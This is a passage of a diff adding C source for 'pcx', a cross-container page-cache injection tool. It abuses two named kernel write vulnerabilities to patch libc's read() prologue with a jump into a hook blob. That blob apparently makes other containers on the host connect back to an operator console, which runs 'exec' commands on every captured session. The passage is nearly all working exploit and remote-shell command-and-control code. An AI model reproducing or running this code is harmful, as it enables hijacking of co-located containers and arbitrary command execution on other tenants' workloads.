+/* ------------------------------------------------------------------ */
+
+static int save_backup(const char *path, const struct pcx_backup *b)
+{
+    int fd = open(path, O_WRONLY | O_CREAT | O_TRUNC, 0600);
+    if (fd < 0) { fprintf(stderr, "[-] open backup %s: %s\n", path, strerror(errno)); return -1; }
+    ssize_t n = write(fd, b, sizeof(*b));
+    close(fd);
+    if (n != (ssize_t)sizeof(*b)) { fprintf(stderr, "[-] write backup failed\n"); return -1; }
+    return 0;
+}
+
+static int load_backup(const char *path, struct pcx_backup *b)
+{
+    int fd = open(path, O_RDONLY);
+    if (fd < 0) return -1;
+    ssize_t n = read(fd, b, sizeof(*b));
+    close(fd);
+    if (n != (ssize_t)sizeof(*b)) return -1;
+    if (b->magic != PCX_MAGIC || b->version != PCX_VERSION) return -1;
+    return 0;
+}
+
+static int do_restore(const char *libc_override, const char *want_backend, int force)
+{
+    struct pcx_backup b;
+    if (load_backup(g_backup_path, &b) < 0) {
+        fprintf(stderr, "[-] no valid backup at %s\n", g_backup_path);
+        return -1;
+    }
+    const char *libc = libc_override && *libc_override ? libc_override : b.libc_path;
+    int fd = open(libc, O_RDONLY);
+    if (fd < 0) { fprintf(stderr, "[-] open %s: %s\n", libc, strerror(errno)); return -1; }
+
+    /* verify build-id if present */
+    if (b.build_id_len > 0) {
+        Elf64_Ehdr eh;
+        uint8_t cur[32]; int curlen = 0;
+        if (pread_full(fd, &eh, sizeof(eh), 0) == 0) {
+            read_build_id(fd, &eh, cur, &curlen);
+            if (curlen != (int)b.build_id_len || memcmp(cur, b.build_id, curlen) != 0) {
+                fprintf(stderr, "[-] libc build-id mismatch (backup is for a different libc)\n");
+                close(fd);
+                return -1;
+            }
+        }
+    }
+
+    g_backend = choose_backend(want_backend);
+    if (!g_backend) { fprintf(stderr, "[-] no write backend available for restore\n"); close(fd); return -1; }
+
+    uint8_t curp[16];
+    if (pread_full(fd, curp, sizeof(curp), (off_t)b.read_foff) < 0) { close(fd); return -1; }
+    if (memcmp(curp, b.orig_prologue, b.hook_len) == 0) {
+        fprintf(stderr, "[*] read() prologue already matches the backup (nothing to restore)\n");
+        close(fd);
+        return 0;
+    }
+    if (curp[0] != 0xE9 && !force) {
+        fprintf(stderr, "[-] read() prologue does not look like our hook; use --force to override\n");
+        close(fd);
+        return -1;
+    }
+
+    if (backend_write_verify(fd, (off_t)b.read_foff, b.orig_prologue, b.hook_len,
+                             "restore read() prologue") < 0) {
+        close(fd);
+        return -1;
+    }
+    if (b.blob_len > 0) {
+        uint8_t *zeros = calloc(1, b.blob_len);
+        if (!zeros) { close(fd); return -1; }
+        if (backend_write_verify(fd, (off_t)b.cave_foff, zeros, b.blob_len, "zero text cave") < 0) {
+            free(zeros);
+            close(fd);
+            return -1;
+        }
+        free(zeros);
+    }
+    close(fd);
+    if (verbose) fprintf(stderr, "[+] restore complete; backup kept at %s\n", g_backup_path);
+    return 0;
+}
+
+/* ------------------------------------------------------------------ */
+/* Manager / console                                                   */
+/* ------------------------------------------------------------------ */
+
+struct sess {
+    int fd;
+    char label[80];
+    char ip[32];
+};
+
+static struct sess g_sess[PCX_MAX_SESS];
+static int g_nsess = 0;
+static int g_target = -1;
+
+static void log_session_list(void)
+{
+    fprintf(stderr, "[*] sessions: %d\n", g_nsess);
+    for (int i = 0; i < g_nsess; i++) {
+        fprintf(stderr, "   [%d]%s %s (%s)\n", i + 1,
+                i == g_target ? "*" : " ", g_sess[i].label, g_sess[i].ip);
+    }
+}
+
+static void send_to_targets(const char *cmd)
+{
+    char line[1024];
+    snprintf(line, sizeof(line), "%s\n", cmd);
+    if (g_target >= 0 && g_target < g_nsess) {
+        (void)send(g_sess[g_target].fd, line, strlen(line), MSG_NOSIGNAL);
+        fprintf(stderr, "[*] -> [%d] %s\n", g_target + 1, cmd);
+    } else {
+        for (int i = 0; i < g_nsess; i++)
+            (void)send(g_sess[i].fd, line, strlen(line), MSG_NOSIGNAL);
+        fprintf(stderr, "[*] -> all (%d): %s\n", g_nsess, cmd);
+    }
+}
+
+static int run_manager(int lfd, int max_sess, const char *libc_opt, const char *backend_opt)
+{
+    int watch_stdin = 1;
+    for (;;) {
+        fd_set rfds;
+        FD_ZERO(&rfds);
+        FD_SET(lfd, &rfds);
+        int maxfd = lfd;
+        if (watch_stdin) { FD_SET(0, &rfds); if (maxfd < 0) maxfd = 0; }
+        for (int i = 0; i < g_nsess; i++) {
+            FD_SET(g_sess[i].fd, &rfds);
+            if (g_sess[i].fd > maxfd) maxfd = g_sess[i].fd;
+        }
+        int r = select(maxfd + 1, &rfds, NULL, NULL, NULL);
+        if (r < 0) { if (errno == EINTR) continue; perror("select"); break; }
+
+        for (int i = 0; i < g_nsess; i++) {
+            if (FD_ISSET(g_sess[i].fd, &rfds)) {
+                char buf[2048];
+                ssize_t n = recv(g_sess[i].fd, buf, sizeof(buf) - 1, 0);
+                if (n <= 0) {
+                    fprintf(stderr, "[*] session closed: %s\n", g_sess[i].label);
+                    close(g_sess[i].fd);
+                    g_sess[i] = g_sess[--g_nsess];
+                    if (g_target >= g_nsess) g_target = -1;
+                    i--;
+                    continue;
+                }
+                buf[n] = 0;
+                fprintf(stderr, "[%s] %s", g_sess[i].label, buf);
+                if (buf[n - 1] != '\n') fprintf(stderr, "\n");
+            }
+        }
+
+        if (FD_ISSET(lfd, &rfds)) {
+            struct sockaddr_in peer;
+            socklen_t pl = sizeof(peer);
+            int fd = accept(lfd, (struct sockaddr *)&peer, &pl);
+            if (fd < 0) continue;
+            struct timeval tv = { 3, 0 };
+            setsockopt(fd, SOL_SOCKET, SO_RCVTIMEO, &tv, sizeof(tv));
+            char label[65];
+            memset(label, 0, sizeof(label));
+            ssize_t n = recv(fd, label, 65, MSG_WAITALL);
+            if (n <= 0) { close(fd); continue; }
+            label[64] = 0;
+            char ip[32];
+            inet_ntop(AF_INET, &peer.sin_addr, ip, sizeof(ip));
+            int dup = 0;
+            for (int j = 0; j < g_nsess; j++)
+                if (strcmp(g_sess[j].label, label) == 0) { dup = 1; break; }
+            if (dup) {
+                fprintf(stderr, "[mgr] REJECT duplicate container=%s peer=%s -> closing\n", label, ip);
+                close(fd);
+                continue;
+            }
+            if (g_nsess >= max_sess) {
+                fprintf(stderr, "[mgr] REJECT container=%s peer=%s (capacity %d full) -> closing\n",
+                        label, ip, max_sess);
+                close(fd);
+                continue;
+            }
+            g_sess[g_nsess].fd = fd;
+            snprintf(g_sess[g_nsess].label, sizeof(g_sess[g_nsess].label), "%s", label);
+            snprintf(g_sess[g_nsess].ip, sizeof(g_sess[g_nsess].ip), "%s", ip);
+            g_nsess++;
+            fprintf(stderr, "[mgr] SESSION %d accepted container=%s peer=%s (active=%d/%d)\n",
+                    g_nsess, label, ip, g_nsess, max_sess);
+            const char *probe = "echo PCX_READY; id 2>/dev/null || /bin/busybox id 2>/dev/null; hostname 2>/dev/null || /bin/busybox hostname 2>/dev/null\n";
+            (void)send(fd, probe, strlen(probe), MSG_NOSIGNAL);
+        }
+
+        if (watch_stdin && FD_ISSET(0, &rfds)) {
+            char line[512];
+            if (!fgets(line, sizeof(line), stdin)) {
+                watch_stdin = 0;
+            } else {
+                char *nl = strchr(line, '\n'); if (nl) *nl = 0;
+                if (strncmp(line, "list", 4) == 0) {
+                    log_session_list();
+                } else if (strncmp(line, "target", 6) == 0) {
+                    char *arg = line + 6; while (*arg == ' ') arg++;
+                    if (strncmp(arg, "all", 3) == 0 || !*arg) { g_target = -1; fprintf(stderr, "[*] target=all\n"); }
+                    else {
+                        int idx = atoi(arg) - 1;
+                        if (idx >= 0 && idx < g_nsess) { g_target = idx; fprintf(stderr, "[*] target=[%d] %s\n", idx + 1, g_sess[idx].label); }
+                        else fprintf(stderr, "[-] no such session\n");
+                    }
+                } else if (strncmp(line, "exec ", 5) == 0) {
+                    send_to_targets(line + 5);
+                } else if (strcmp(line, "unhook") == 0) {
+                    if (do_restore(libc_opt, backend_opt, 0) == 0)
+                        fprintf(stderr, "[*] unhook done: read() prologue restored, cave zeroed\n");
+                } else if (strcmp(line, "quit") == 0 || strcmp(line, "exit") == 0) {
+                    break;
+                } else if (strcmp(line, "help") == 0 || line[0] == 0) {
+                    fprintf(stderr, "commands: list | target <n|all> | exec <cmd> | unhook | quit\n");
+                } else {
+                    fprintf(stderr, "[-] unknown command (try: list, target, exec, unhook, quit)\n");
+                }
+            }
+        }
+    }
+    for (int i = 0; i < g_nsess; i++) close(g_sess[i].fd);
+    close(lfd);
+    return 0;
+}
+
+/* ------------------------------------------------------------------ */
+/* libc resolution / local IP                                          */
+/* ------------------------------------------------------------------ */
+
+static const char *const libc_candidates[] = {
+    "/usr/lib/x86_64-linux-gnu/libc.so.6",
+    "/lib/x86_64-linux-gnu/libc.so.6",
+    "/usr/lib64/libc.so.6",
+    "/lib64/libc.so.6",
+    "/usr/lib/libc.so.6",
+    "/lib/libc.so.6",
+    NULL,
+};
+
+static int resolve_libc(const char *given, char *out, size_t outsz)
+{
+    if (given && *given) {
+        if (access(given, R_OK) != 0) { fprintf(stderr, "[-] libc not readable: %s\n", given); return -1; }
+        snprintf(out, outsz, "%s", given);
+        return 0;
+    }
+    for (int i = 0; libc_candidates[i]; i++) {
+        if (access(libc_candidates[i], R_OK) == 0) {
+            snprintf(out, outsz, "%s", libc_candidates[i]);
+            return 0;
+        }
+    }
+    fprintf(stderr, "[-] could not find libc.so.6 (use --libc PATH)\n");
+    return -1;
+}
+
+static int local_ipv4(char *out, size_t outsz)
+{
+    struct ifreq ifr;
+    const char *names[] = { "eth0", "ens3", "enp0s3", "wlan0", NULL };
+    int s = socket(AF_INET, SOCK_DGRAM, 0);
+    if (s < 0) return -1;
+    for (int i = 0; names[i]; i++) {
+        memset(&ifr, 0, sizeof(ifr));
+        snprintf(ifr.ifr_name, sizeof(ifr.ifr_name), "%s", names[i]);
+        if (ioctl(s, SIOCGIFADDR, &ifr) == 0) {
+            struct sockaddr_in *sin = (struct sockaddr_in *)&ifr.ifr_addr;
+            if (inet_ntop(AF_INET, &sin->sin_addr, out, (socklen_t)outsz)) { close(s); return 0; }
+        }
+    }
+    close(s);
+    return -1;
+}
+
+static uint32_t ip_to_le(const char *ip)
+{
+    uint8_t o[4];
+    if (sscanf(ip, "%hhu.%hhu.%hhu.%hhu", &o[0], &o[1], &o[2], &o[3]) != 4) return 0;
+    return (uint32_t)o[0] | ((uint32_t)o[1] << 8) | ((uint32_t)o[2] << 16) | ((uint32_t)o[3] << 24);
+}
+
+static uint16_t port_to_be(int port)
+{
+    return (uint16_t)(((port >> 8) & 0xff) | ((port & 0xff) << 8));
+}
+
+/* ------------------------------------------------------------------ */
+/* Commands                                                            */
+/* ------------------------------------------------------------------ */
+
+static int cmd_probe(int argc, char **argv)
+{
+    const char *libc_opt = NULL;
+    for (int i = 0; i < argc; i++) {
+        if (strcmp(argv[i], "--libc") == 0 && i + 1 < argc) libc_opt = argv[++i];
+    }
+    if (resolve_libc(libc_opt, g_libc_path, sizeof(g_libc_path)) < 0) return 1;
+    struct layout L;
+    if (discover_layout(g_libc_path, &L) < 0) return 1;
+    printf("libc                 : %s\n", L.path);
+    printf("build-id             : ");
+    for (int i = 0; i < L.build_id_len; i++) printf("%02x", L.build_id[i]);
+    printf("\n");
+    printf("RX segment           : va=0x%llx foff=0x%llx size=0x%llx\n",
+           (unsigned long long)L.text_va, (unsigned long long)L.text_foff,
+           (unsigned long long)L.text_size);
+    printf("text cave            : va=0x%llx foff=0x%llx size=%llu (need %llu)\n",
+           (unsigned long long)L.cave_va, (unsigned long long)L.cave_foff,
+           (unsigned long long)L.cave_size, (unsigned long long)hook_blob_len);
+    printf("gate slack           : va=0x%llx\n", (unsigned long long)L.gate_va);
+    printf("read                 : va=0x%llx foff=0x%llx endbr64=%d\n",
+           (unsigned long long)L.read_va, (unsigned long long)L.read_foff, L.has_endbr);
+    printf("prologue             : %s ; hook_len=%d\n", prologue_name(L.prologue_kind), L.hook_len);
+    if (L.prologue_kind == PROLOGUE_OLD_CMPB)
+        printf("__libc_single_threaded: 0x%llx\n", (unsigned long long)L.single_thr_va);
+    printf("\nwrite backends:\n");
+    if (dw_probe() == 0)
+        printf("  %s%-10s%s %sCVE-2026-145930 (Dirty Wrap)%s : %savailable%s\n",
+               C_BOLD, "dirtywrap", C_RESET, C_CYAN, C_RESET, C_GREEN, C_RESET);
+    else
+        printf("  %s%-10s%s %sCVE-2026-145930 (Dirty Wrap)%s : %sunavailable%s (tls ULP not usable)\n",
+               C_BOLD, "dirtywrap", C_RESET, C_CYAN, C_RESET, C_RED, C_RESET);
+    if (afalg_probe() == 0)
+        printf("  %s%-10s%s %sCVE-2026-31431  (Copy Fail)%s : %savailable%s\n",
+               C_BOLD, "afalg", C_RESET, C_CYAN, C_RESET, C_GREEN, C_RESET);
+    else
+        printf("  %s%-10s%s %sCVE-2026-31431  (Copy Fail)%s : %sunavailable%s (algif_aead/authencesn bind failed)\n",
+               C_BOLD, "afalg", C_RESET, C_CYAN, C_RESET, C_RED, C_RESET);
+    printf("\ndry-run              : %sOK%s\n", C_GREEN, C_RESET);
+    close(L.fd);
+    return 0;
+}
+
+static int cmd_inject(int argc, char **argv)
+{
+    const char *libc_opt = NULL, *backend_opt = "auto", *lhost = NULL;
+    int lport = PCX_DEFAULT_PORT, max_sess = PCX_DEFAULT_MAX;
+    for (int i = 0; i < argc; i++) {
+        if (strcmp(argv[i], "--libc") == 0 && i + 1 < argc) libc_opt = argv[++i];
+        else if (strcmp(argv[i], "--backend") == 0 && i + 1 < argc) backend_opt = argv[++i];
+        else if (strcmp(argv[i], "--lhost") == 0 && i + 1 < argc) lhost = argv[++i];
+        else if (strcmp(argv[i], "--lport") == 0 && i + 1 < argc) lport = atoi(argv[++i]);
+        else if (strcmp(argv[i], "--max") == 0 && i + 1 < argc) max_sess = atoi(argv[++i]);
+        else if (strcmp(argv[i], "--backup") == 0 && i + 1 < argc) snprintf(g_backup_path, sizeof(g_backup_path), "%s", argv[++i]);
+        else if (strcmp(argv[i], "--quiet") == 0) verbose = 0;
+    }
+    if (max_sess < 1) max_sess = 1;
+    if (max_sess > PCX_MAX_SESS) max_sess = PCX_MAX_SESS;
+
+    if (resolve_libc(libc_opt, g_libc_path, sizeof(g_libc_path)) < 0) return 1;
+    struct layout L;
+    if (discover_layout(g_libc_path, &L) < 0) return 1;
+
+    if (access(g_backup_path, F_OK) == 0) {
+        fprintf(stderr, "[-] backup %s already exists; restore the previous injection first\n", g_backup_path);
+        return 1;
+    }
+
+    char myip[64] = {0};
+    if (!lhost) {
+        if (local_ipv4(myip, sizeof(myip)) < 0) {
+            fprintf(stderr, "[-] cannot determine local IPv4; pass --lhost\n");
+            return 1;
+        }
+        lhost = myip;
+    }
+    uint32_t ip_le = ip_to_le(lhost);
+    if (!ip_le) { fprintf(stderr, "[-] bad --lhost %s\n", lhost); return 1; }
+    uint16_t port_be = port_to_be(lport);
+    L.ip_le = ip_le; L.port_be = port_be;
+
+    /* bind/listen BEFORE hook goes live */
+    int lfd = socket(AF_INET, SOCK_STREAM, 0);
+    if (lfd < 0) die("socket");
+    int one = 1;
+    setsockopt(lfd, SOL_SOCKET, SO_REUSEADDR, &one, sizeof(one));
+    struct sockaddr_in sa;
+    memset(&sa, 0, sizeof(sa));
+    sa.sin_family = AF_INET;
+    sa.sin_addr.s_addr = htonl(INADDR_ANY);
+    sa.sin_port = htons((uint16_t)lport);
+    if (bind(lfd, (struct sockaddr *)&sa, sizeof(sa)) < 0) die("bind");
+    if (listen(lfd, 128) < 0) die("listen");
+
+    g_backend = choose_backend(backend_opt);
+    if (!g_backend) {
+        fprintf(stderr, "[-] no usable write backend:\n");
+        fprintf(stderr, "      dirtywrap  CVE-2026-145930 (Dirty Wrap) : %sunavailable%s (tls ULP not usable)\n", C_RED, C_RESET);
+        fprintf(stderr, "      afalg      CVE-2026-31431  (Copy Fail) : %sunavailable%s (algif_aead/authencesn bind failed)\n", C_RED, C_RESET);
+        return 1;
+    }
+    fprintf(stderr, "[*] libc=%s cave=%llu gate=0x%llx hook_len=%d backend=%s%s%s [%s%s%s]\n",
+            L.path, (unsigned long long)L.cave_size, (unsigned long long)L.gate_va,
+            L.hook_len, C_BOLD, backend_name(g_backend), C_RESET, C_CYAN, backend_cve(g_backend), C_RESET);
+    if (verbose) fprintf(stderr, "[*] lhost=%s lport=%d max=%d backup=%s\n", lhost, lport, max_sess, g_backup_path);
+
+    uint8_t blob[2048];
+    if (hook_blob_len > sizeof(blob)) { fprintf(stderr, "[-] hook blob too large\n"); return 1; }
+    if (build_hook_blob(&L, ip_le, port_be, blob, sizeof(blob)) < 0) return 1;
+
+    uint8_t orig[16];
+    if (pread_full(L.fd, orig, sizeof(orig), (off_t)L.read_foff) < 0) return 1;
+
+    struct pcx_backup bk;
+    memset(&bk, 0, sizeof(bk));
+    bk.magic = PCX_MAGIC;
+    bk.version = PCX_VERSION;
+    snprintf(bk.libc_path, sizeof(bk.libc_path), "%s", L.path);
+    bk.read_foff = L.read_foff;
+    bk.read_va = L.read_va;
+    bk.cave_foff = L.cave_foff;
+    bk.cave_va = L.cave_va;
+    bk.gate_va = L.gate_va;
+    bk.hook_len = (uint32_t)L.hook_len;
+    bk.prologue_kind = (uint32_t)L.prologue_kind;
+    bk.blob_len = (uint32_t)hook_blob_len;
+    bk.backend = (uint32_t)g_backend;
+    memcpy(bk.orig_prologue, orig, sizeof(orig));
+    bk.build_id_len = (uint32_t)L.build_id_len;
+    memcpy(bk.build_id, L.build_id, L.build_id_len);
+    if (save_backup(g_backup_path, &bk) < 0) return 1;
+
+    /* 1) place blob in the cave, verify */
+    if (backend_write_verify(L.fd, (off_t)L.cave_foff, blob, hook_blob_len, "hook blob") < 0) {
+        fprintf(stderr, "[-] aborting before touching read()\n");
+        return 1;
+    }
+
+    /* 2) activate: E9 rel32 + NOP padding over read() prologue */
+    uint8_t hook[16];
+    memset(hook, 0x90, sizeof(hook));
+    hook[0] = 0xE9;
+    int32_t disp = (int32_t)(L.cave_va - (L.read_va + 5));
+    memcpy(hook + 1, &disp, 4);
+    if (backend_write_verify(L.fd, (off_t)L.read_foff, hook, (size_t)L.hook_len, "read() hook") < 0) {
+        fprintf(stderr, "[-] failed to activate hook; restoring prologue\n");
+        (void)backend_write(L.fd, (off_t)L.read_foff, orig, (size_t)L.hook_len);
+        return 1;
+    }
+    close(L.fd);
+    fprintf(stderr, "[+] hook active. Waiting for sibling containers (Ctrl-C / 'quit' to stop).\n");
+    return run_manager(lfd, max_sess, libc_opt, NULL);
+}
+
+static void usage(void)
+{
+    fprintf(stderr,
+        "pcx -- cross-container page-cache injection tool\n"
+        "usage:\n"
+        "  pcx probe   [--libc PATH]\n"
+        "  pcx inject  [--libc PATH] [--backend auto|dirtywrap|afalg]\n"
+        "              [--lhost IP] [--lport PORT] [--max N] [--backup PATH] [--quiet]\n"
+        "  pcx restore [--libc PATH] [--backend auto|dirtywrap|afalg] [--backup PATH] [--force]\n"
+        "\n"
+        "backends:\n"
+        "  dirtywrap  CVE-2026-145930 (Dirty Wrap)  kTLS splice page-cache write\n"
+        "  afalg      CVE-2026-31431  (Copy Fail)   AF_ALG authencesn 4-byte write\n"
+        "  auto (default): prefer dirtywrap, fall back to afalg\n"
+        "console commands (stdin): list | target <n|all> | exec <cmd> | unhook | quit\n");
+}
+
+int main(int argc, char **argv)
+{
+    if (argc < 2) { usage(); return 1; }
+    if (strcmp(argv[1], "probe") == 0) return cmd_probe(argc - 2, argv + 2);
+    if (strcmp(argv[1], "inject") == 0) return cmd_inject(argc - 2, argv + 2);
+    if (strcmp(argv[1], "restore") == 0) {
+        const char *libc_opt = NULL, *backend_opt = "auto";
+        int force = 0;
+        for (int i = 2; i < argc; i++) {
+            if (strcmp(argv[i], "--libc") == 0 && i + 1 < argc) libc_opt = argv[++i];
+            else if (strcmp(argv[i], "--backend") == 0 && i + 1 < argc) backend_opt = argv[++i];
+            else if (strcmp(argv[i], "--backup") == 0 && i + 1 < argc) snprintf(g_backup_path, sizeof(g_backup_path), "%s", argv[++i]);
+            else if (strcmp(argv[i], "--force") == 0) force = 1;
+        }
+        return do_restore(libc_opt, backend_opt, force) == 0 ? 0 : 1;
+    }
+    usage();
+    return 1;
+}
